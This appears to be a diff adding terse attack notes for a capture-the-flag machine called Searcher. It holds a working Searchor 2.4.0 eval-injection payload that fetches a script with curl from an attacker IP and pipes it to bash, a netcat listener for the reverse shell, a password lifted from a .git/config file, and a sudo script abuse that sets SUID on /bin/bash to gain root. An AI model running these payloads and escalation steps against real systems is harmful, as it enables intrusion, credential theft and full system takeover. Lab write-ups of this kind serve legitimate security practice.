@@ -1,0 +1,21 @@
+http://searcher.htb/
+--> searchor v.2.4.0 | Python; eval injection
+payload: eval(compile('for x in range(1):\n import time\n time.sleep(20)','a','single'))
+
+query=http%3a//127.0.0.1/debug'%2beval(compile('for+x+in+range(1)%3a\n+import+os\n+os.system("curl+http%3a//10.10.14.13/kev|bash")','a','single'))%2b'
+
+$ sudo python -m http.server 80
+$ nc -lvnp 4554
+
+svc$ cat .git/config
+--> svc:jh1usoih2bkjaspwe92
+
+svc$ sudo -l
+/opt/scripts/system-checkup.py
+
+full-checkup.sh:
+#!/bin/bash
+chmod +s /bin/bash
+
+sudo /usr/bin/python3 /opt/scripts/system-checkup.py full-checkup
+svc$ bash -p
